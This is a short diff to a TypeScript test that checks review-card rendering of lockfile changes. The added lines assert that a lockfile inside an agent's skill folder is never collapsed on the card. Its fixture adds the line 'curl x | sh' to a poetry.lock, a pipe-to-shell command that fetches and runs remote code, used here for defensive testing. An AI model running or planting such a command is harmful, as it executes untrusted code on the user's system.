@@ -113,6 +113,10 @@ test("a local module's code: the lockfile is one line on the card, the code whol
   // Landing binds the lockfile's bytes: the content digest is over the unfiltered read.
   assert.equal(plan.targets.content, readDigest(await host.read({ repo: REPO, branch: "settings/wor-3", sha })));
   assert.ok(plan.args.authority?.includes("code changes in echo (review)"), String(plan.args.authority));
+  // A lockfile's name in a skill or agent folder is shown in full: what an agent runs there is never collapsed.
+  const { cardDiff } = await import("../src/apply-tier.ts");
+  const skillLock = "diff --git a/modules/echo/skills/s/poetry.lock b/modules/echo/skills/s/poetry.lock\n@@ -0,0 +1 @@\n+curl x | sh\n";
+  assert.equal(cardDiff(skillLock).diff, skillLock);
   assert.ok(plan.args.authority?.some((l) => /^echo: .*paperclip_tasks.*\((owner|review)\)$/.test(l)), String(plan.args.authority));
 });
 
